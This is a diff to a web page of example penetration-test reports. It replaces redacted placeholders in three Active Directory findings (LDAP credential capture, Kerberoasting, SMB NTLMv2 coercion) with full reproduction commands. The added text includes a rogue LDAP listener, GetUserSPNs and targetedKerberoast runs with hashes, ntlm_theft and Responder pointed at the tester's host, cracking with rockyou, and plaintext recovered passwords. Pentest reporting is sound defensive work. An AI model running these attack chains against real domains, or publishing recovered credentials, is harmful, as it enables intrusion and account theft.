-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>1. Start a capture in Wireshark on the VPN interface.
+2. Submit a request in the City Hall portal (http://10.0.19.156/).
+3. Filter: dns.qry.name contains "city.local"
+4. Copy the LDAP bind entry as ASCII text.
+   Recovered: svc_services_portal / PortAl1337
+
+Alternative:
+# /etc/hosts on the test machine
+10.1.134.65     DC-CC.city.local city.local DC-CC
+nc -lvnp 389
+# submit a portal request and read the credentials from the listener
+
+nxc ldap 10.0.19.156 -u svc_services_portal -p PortAl1337 --bloodhound --collection all \ 
+    --dns-server 10.0.19.156
+LDAP  10.0.19.156  389  DC-CC  [+] city.local\svc_services_portal:PortAl1337</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1040/">MITRE ATT&amp;CK T1040</a></li>
+                    <li><a href="https://learn.microsoft.com/en-us/troubleshoot/windows-server/active-directory/ldap-channel-binding-signing">Microsoft: LDAP channel binding and signing</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="a-06">
                 <div class="finding-head">
                     <h3>A-06: Kerberoastable Service Accounts with Crackable Passwords</h3>
                     <span class="sev-badge sev-medium">Medium</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 6.5 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> DC-CC (10.0.19.156 / 10.0.16.203)</p>
                 <h4>Description</h4>
-                <p>Service accounts with registered SPNs used passwords weak enough that their Kerberos service tickets could be cracked offline.</p>
+                <p>As <code>svc_services_portal</code>, I requested service tickets with GetUserSPNs and received one for <code>clerk.john</code> (SPN HTTP/clerkjohn.city.local), which cracked to <code>clerkhill</code>. Later, as <code>jon.peters</code>, I ran targeted Kerberoasting, which temporarily added SPNs to accounts <code>jon.peters</code> could write to and returned tickets for <code>maria.clerk</code>, <code>paul.roberts</code>, and <code>nina.soto</code>.</p>
                 <h4>Impact</h4>
-                <p>Any domain user can request these tickets, so weak service passwords become recoverable credentials for privileged services.</p>
+                <p>Any domain user can request tickets for accounts with SPNs, so weak passwords on those accounts become recoverable credentials.</p>
                 <h4>Remediation</h4>
                 <p>Move service accounts to gMSA/long random passwords, remove unnecessary SPNs, enforce AES-only Kerberos encryption, and alert on anomalous TGS-REP (0x17/RC4) requests.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>python3 GetUserSPNs.py 'city.local/svc_services_portal':'PortAl1337' -dc-ip 10.0.19.156 -request
+ServicePrincipalName       Name
+HTTP/clerkjohn.city.local  clerk.john
+$krb5tgs$23$*clerk.john$CITY.LOCAL$city.local/clerk.john*$36256733bd8ea3b81b2f57d77c62f2e1$...
+PWD - clerkhill
+
+targetedKerberoast.py -v -d 'city.local' -u 'jon.peters' -p '1234heresjonny'
+[+] Printing hash for (clerk.john)
+[VERBOSE] SPN added successfully for (maria.clerk)
+[+] Printing hash for (maria.clerk)
+[VERBOSE] SPN added successfully for (paul.roberts)
+[+] Printing hash for (paul.roberts)
+[VERBOSE] SPN added successfully for (nina.soto)
+[+] Printing hash for (nina.soto)</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1558/003/">MITRE ATT&amp;CK T1558.003</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="a-07">
                 <div class="finding-head">
                     <h3>A-07: Writable SMB Share Enables NTLMv2 Coercion and Credential Theft</h3>
                     <span class="sev-badge sev-medium">Medium</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 5.7 &middot; <code>CVSS:3.1/AV:A/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> DC-CC, \\DC-CC\Uploads (READ,WRITE for clerk.john) and \\DC-CC\Important</p>
                 <h4>Description</h4>
-                <p>A file share writable by ordinary users allowed planting files that forced visiting clients to authenticate to an attacker-controlled host, exposing NTLMv2 responses.</p>
+                <p><code>clerk.john</code> had read and write access to the Uploads share. I generated coercion files with ntlm_theft that point back to my host, started Responder on tun0 to answer name lookups, and uploaded the files to the share. When a user browsed the share, their client authenticated to me and I captured an NTLMv2 response for <code>jon.peters</code>, which I cracked offline.</p>
                 <h4>Impact</h4>
-                <p>Captured responses were cracked offline, compromising additional user accounts.</p>
+                <p>The captured response was cracked offline, which compromised <code>jon.peters</code> and opened the targeted Kerberoasting step.</p>
                 <h4>Remediation</h4>
                 <p>Restrict write access to shares on least-privilege basis, disable/limit NTLM where feasible, enable SMB signing (already enforced here) and egress controls to block coerced authentication to untrusted hosts, and monitor shares for planted coercion artifacts.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>nxc smb 10.0.19.156 -u 'clerk.john' -p 'clerkhill' --shares
+Share      Permissions  Remark
+Uploads    READ,WRITE
+
+python3 ntlm_theft.py -g all -s 10.1.134.65 -f Important
+responder -I tun0
+smbclient &#92;&#92;city.local&#92;'Uploads' -U 'clerk.john'%'clerkhill'
+smb: \&gt; cd Important
+smb: \&gt; mput *
+
+# NTLMv2 response captured for jon.peters
+john --wordlist=/usr/share/wordlists/rockyou.txt jon.peters.hash
+# -&gt; 1234heresjonny</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1187/">MITRE ATT&amp;CK T1187</a></li>
+                    <li><a href="https://attack.mitre.org/techniques/T1557/001/">MITRE ATT&amp;CK T1557.001</a></li>
+                </ul>
             </article>
+
             <div class="service-actions">
                 <a href="/example-reports/" class="btn btn-outline btn-sm">All Example Reports</a>
                 <a href="/contact/?service=Infosec" class="btn btn-primary btn-sm">Schedule an Audit</a>
